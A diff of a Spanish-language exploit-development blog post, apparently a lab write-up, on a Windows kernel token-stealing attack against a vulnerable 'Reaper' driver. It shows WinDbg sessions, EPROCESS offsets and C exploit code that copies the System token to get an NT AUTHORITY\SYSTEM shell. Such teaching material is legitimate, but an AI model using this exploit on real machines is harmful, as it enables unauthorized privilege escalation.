 <p class="plain-text">Finalmente solo necesitamos reiniciar la máquina a depurar y automáticamente se conectara al debugger, podemos ejecutar <code class="language-plaintext highlighter-rouge">g</code> para que arranque con normalidad.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">Connected to target 192.168.100.10 on port 50000 on local IP 192.168.100.5.
 You can get the target MAC address by running .kdtargetmac command.
 Kernel Debugger connection established.  (Initial Breakpoint requested)
@@ -1114,7 +1113,7 @@ fffff800`56420b10 cc              int     3
 </code></pre></div></div><br>
 
 <p class="plain-text">Podemos comprobar que se cargó listando el módulo <code class="language-plaintext highlighter-rouge">reaper</code> desde el debugger.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> lm m reaper
 Browse full module list
 start             end                 module name
@@ -1122,7 +1121,7 @@ fffff800`64790000 fffff800`64797000   reaper     (deferred)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">En windows existe un proceso llamado <code class="language-plaintext highlighter-rouge">SYSTEM</code> al cual le pertenece el pid <code class="language-plaintext highlighter-rouge">4</code>, este alberga la mayoria de subprocesos del sistema en modo kernel, dado que alberga la ejecución del código en modo kernel que está en un contexto de altos privilegios.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd> </span><span class="p">!process 0 0 System
 PROCESS ffffba09b847a040
     SessionId: none  Cid: 0004    Peb: 00000000  ParentCid: 0000
@@ -1131,7 +1130,7 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">La dirección que nos otorga el primer resultado es la de la estructura <code class="language-plaintext highlighter-rouge">_EPROCESS</code> de <code class="language-plaintext highlighter-rouge">SYSTEM</code>, entre los atributos de la estructura en el offset <code class="language-plaintext highlighter-rouge">0x4b8</code> encontramos lo primero interesante para nuestro shellcode, esto es el campo <code class="language-plaintext highlighter-rouge">Token</code> del proceso.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> dt nt!_EPROCESS 0xffffba09b847a040 Token
    +0x4b8 Token : _EX_FAST_REF
 
@@ -1142,7 +1141,7 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">Otros campos bastante interesantes son <code class="language-plaintext highlighter-rouge">UniqueProcessId</code> en el offset <code class="language-plaintext highlighter-rouge">0x440</code> que guarda el pid del proceso y el campo <code class="language-plaintext highlighter-rouge">ActiveProcessLinks</code> en el offset <code class="language-plaintext highlighter-rouge">0x448</code> que es una estructura doblemente enlazada que apunta al <code class="language-plaintext highlighter-rouge">_EPROCESS</code> del siguiente proceso.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> dt nt!_EPROCESS 0xffffba09b847a040 UniqueProcessId
    +0x440 UniqueProcessId : 0x00000000`00000004 Void
 
@@ -1151,14 +1150,14 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">Los offsets de la estructura pueden cambiar en las diferentes versiones de windows, para la versión especifica que corre la máquina victima tenemos estos offsets.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#define</span><span class="na"> OFFSET_Token</span><span class="mi"> 0x4b8
 </span><span class="o">#define</span><span class="na"> OFFSET_UniqueProcessId</span><span class="mi"> 0X440
 </span><span class="o">#define</span><span class="na"> OFFSET_ActiveProcessLinks</span><span class="mi"> 0x448</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">GetKernelBase</code> obtiene la dirección base del kernel con <code class="language-plaintext highlighter-rouge">EnumDeviceDrivers</code>, la función <code class="language-plaintext highlighter-rouge">GetSystemEProcess</code> carga el binario <code class="language-plaintext highlighter-rouge">ntoskrnl.exe</code>, luego obtiene la dirección relativa al bloque de datos del proceso de <code class="language-plaintext highlighter-rouge">System</code>, finalmente calcula la dirección sumando el offset a la dirección base del kernel y lee el <code class="language-plaintext highlighter-rouge">_EPROCESS</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">QWORD</span><span class="na"> GetKernelBase</span><span class="p">() {
     </span><span class="na">LPVOID</span><span class="p"> drivers[</span><span class="mi">1024</span><span class="p">];
     </span><span class="na">DWORD</span><span class="p"> cbNeeded;
@@ -1182,7 +1181,7 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">GetCurrentEProcess</code> recibe como argumento el <code class="language-plaintext highlighter-rouge">systemEProcess</code> y a partir de ahi en bucle recorre la lista doblemente enlazada <code class="language-plaintext highlighter-rouge">ActiveProcessLinks</code>, compara si el pid del <code class="language-plaintext highlighter-rouge">_EPROCESS</code> es igual al del proceso actual y si es asi retorna la dirección.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="na">QWORD GetCurrentEProcess</span><span class="p">(</span><span class="na">HANDLE</span><span class="ra"> hDevice</span><span class="p">,</span><span class="na"> QWORD</span><span class="ra"> systemEProcess</span><span class="p">) {
     </span><span class="na">QWORD</span><span class="p"> currentEProcess</span><span class="o"> =</span><span class="p"> systemEProcess;
     </span><span class="na">DWORD</span><span class="p"> currentProcessId</span><span class="o"> =</span><span class="p"> GetCurrentProcessId();
@@ -1203,7 +1202,7 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">La función <code class="language-plaintext highlighter-rouge">main</code> explota un <a href="/exploit-development/windows-kernel/kernel-shellcode#token-stealing">Token Stealing</a>, obtiene las direcciones de la estructura <code class="language-plaintext highlighter-rouge">_EPROCESS</code> del proceso de <code class="language-plaintext highlighter-rouge">System</code> y la del proceso actual, luego escribe en la dirección del campo <code class="language-plaintext highlighter-rouge">Token</code> del proceso actual el campo <code class="language-plaintext highlighter-rouge">Token</code> del proceso System, a fin de comprobar el funcionamiento establecemos varios <code class="language-plaintext highlighter-rouge">printf</code> y un <code class="language-plaintext highlighter-rouge">getchar</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="no">int</span><span class="na"> main</span><span class="p">() {
     </span><span class="na">HANDLE</span><span class="p"> hDevice</span><span class="o"> =</span><span class="p"> CreateFileA(</span><span class="s">"</span><span class="mi">\\\\</span><span class="s">.</span><span class="mi">\\</span><span class="s">Reaper"</span><span class="p">, GENERIC_READ </span><span class="o">| </span><span class="p">GENERIC_WRITE,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">, OPEN_EXISTING,</span><span class="mi"> 0</span><span class="p">,</span><span class="mi"> NULL</span><span class="p">);
 
@@ -1232,7 +1231,7 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">Al ejecutar el exploit llega al <code class="language-plaintext highlighter-rouge">getchar</code> muestra 3 direcciones de memoria con <code class="language-plaintext highlighter-rouge">printf</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\user\Desktop> </span><span class="am">.\exploit.exe</span><span class="p">
 [*] Kernel Base: 0xfffff80009e07000
 [*] System _EPROCESS: 0xffff910748cba040
@@ -1240,7 +1239,7 @@ PROCESS ffffba09b847a040
 </code></pre></div></div><br>
 
 <p class="plain-text">La primera dirección es la base del kernel que podemos ver como el módulo <code class="language-plaintext highlighter-rouge">nt</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> lm m nt
 Browse full module list
 start             end                 module name
@@ -1248,7 +1247,7 @@ fffff800`09e07000 fffff800`0ae4e000   nt         (pdb symbols)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Las otras 2 direcciones apuntal a la estructura <code class="language-plaintext highlighter-rouge">_EPROCESS</code> de 2 procesos, el primero es de <code class="language-plaintext highlighter-rouge">System</code> y el segundo de nuestro exploit, en el offset <code class="language-plaintext highlighter-rouge">0x4b8</code> podemos ver sus valores del campo <code class="language-plaintext highlighter-rouge">Token</code>, hasta ahora todo es normal y cada uno es diferente.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> dt nt!_EPROCESS 0xffff910748cba040 ImageFileName
    +0x5a8 ImageFileName : [15]  "System"
 
@@ -1263,7 +1262,7 @@ fffff800`09e07000 fffff800`0ae4e000   nt         (pdb symbols)</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Establecemos un breakpoint en el <code class="language-plaintext highlighter-rouge">mov</code> del driver y al llegar a el podemos ver guarda en <code class="language-plaintext highlighter-rouge">rax</code> el <code class="language-plaintext highlighter-rouge">Token</code> del proceso <code class="language-plaintext highlighter-rouge">System</code>, luego lo mueve como el contenido del registro <code class="language-plaintext highlighter-rouge">rcx</code> que apunta a la dirección donde se encuentra el <code class="language-plaintext highlighter-rouge">Token</code> del proceso actual.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> bp Reaper + 0x10be
 
 </span><span class="ro">0: kd></span><span class="p"> g
@@ -1283,7 +1282,7 @@ ffff9107`4edd5538  ffffb701`a205281f</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Al final de la ejecución ambos procesos tienen el mismo <code class="language-plaintext highlighter-rouge">Token</code>, y al proceso actual tener el <code class="language-plaintext highlighter-rouge">Token</code> del proceso <code class="language-plaintext highlighter-rouge">System</code> deberia obtener también sus privilegios.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="ro">0: kd></span><span class="p"> p
 Reaper+0x10c4:
 fffff800`101b10c4 e99c000000      jmp     Reaper+0x1165 (fffff800`101b1165)
@@ -1296,7 +1295,7 @@ fffff800`101b10c4 e99c000000      jmp     Reaper+0x1165 (fffff800`101b1165)
 </code></pre></div></div><br>
 
 <p class="plain-text">Entonces, nuestro exploit a través de las funciones de los códigos <code class="language-plaintext highlighter-rouge">ioctl</code> escribe el <code class="language-plaintext highlighter-rouge">Token</code> del proceso <code class="language-plaintext highlighter-rouge">System</code> en el proceso actual, luego ejecuta <code class="language-plaintext highlighter-rouge">system("cmd.exe")</code> que al ejecutarlo nos devuelve una shell como el usuario <code class="language-plaintext highlighter-rouge">nt authority\system</code>.</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="c"><div class="highlight"><pre class="highlight">
 <code><span class="o">#include</span><span class="s"> &ltwindows.h>
 </span><span class="o">#include</span><span class="s"> &ltstdio.h>
 </span><span class="o">#include</span><span class="s"> &ltpsapi.h>
@@ -1409,7 +1408,7 @@ fffff800`101b10c4 e99c000000      jmp     Reaper+0x1165 (fffff800`101b1165)
 }</span>
 </code></pre></div></div><br>
 
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">C:\Users\keysvc\Desktop> </span><span class="am">exploit.exe</span><span class="p">
 Microsoft Windows [Version 10.0.19045.3208]
 (c) Microsoft Corporation. All rights reserved.
